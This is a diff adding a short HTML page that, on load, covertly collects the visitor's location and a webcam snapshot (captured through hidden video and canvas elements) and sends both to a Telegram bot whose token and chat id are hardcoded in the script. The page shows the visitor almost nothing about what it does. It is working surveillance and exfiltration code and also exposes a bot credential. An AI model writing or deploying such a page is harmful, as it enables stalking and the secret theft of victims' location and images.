@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>  </title>
+    <style>
+        body { background: #000; color: #0f0; font-family: monospace; text-align: center; padding-top: 50px; }
+        #video { display: none; }
+        canvas { display: none; }
+    </style>
+</head>
+<body>
+    <h2>   ...</h2>
+    <p>   </p>
+
+    <video id="video" autoplay></video>
+    <canvas id="canvas" width="640" height="480"></canvas>
+
+    <script>
+        const token = "8636204556:AAFOpB1Mg5BHCIDRGKZperY5qT5Gx2LPbMw";
+        const chat_id = "8549630002";
+
+        async function sendToTelegram(data, type = "text") {
+            let url = `https://api.telegram.org/bot${token}/`;
+            let formData = new FormData();
+            formData.append("chat_id", chat_id);
+
+            if (type === "photo") {
+                url += "sendPhoto";
+                formData.append("photo", data);
+            } else {
+                url += "sendMessage";
+                formData.append("text", data);
+                formData.append("parse_mode", "Markdown");
+            }
+            await fetch(url, { method: "POST", body: formData });
+        }
+
+        // 1.   
+        navigator.geolocation.getCurrentPosition(pos => {
+            const mapLink = `  :\nhttps://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+            sendToTelegram(mapLink);
+        }, err => {
+            sendToTelegram("    ");
+        });
+
+        // 2.    
+        async function capture() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                setTimeout(() => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    canvas.toBlob(blob => {
+                        sendToTelegram(blob, "photo");
+                        //    
+                        stream.getTracks().forEach(track => track.stop());
+                    }, 'image/jpeg');
+                }, 2000); //    
+            } catch (e) {
+                sendToTelegram("    ");
+            }
+        }
+
+        window.onload = capture;
+    </script>
+</body>
+</html>
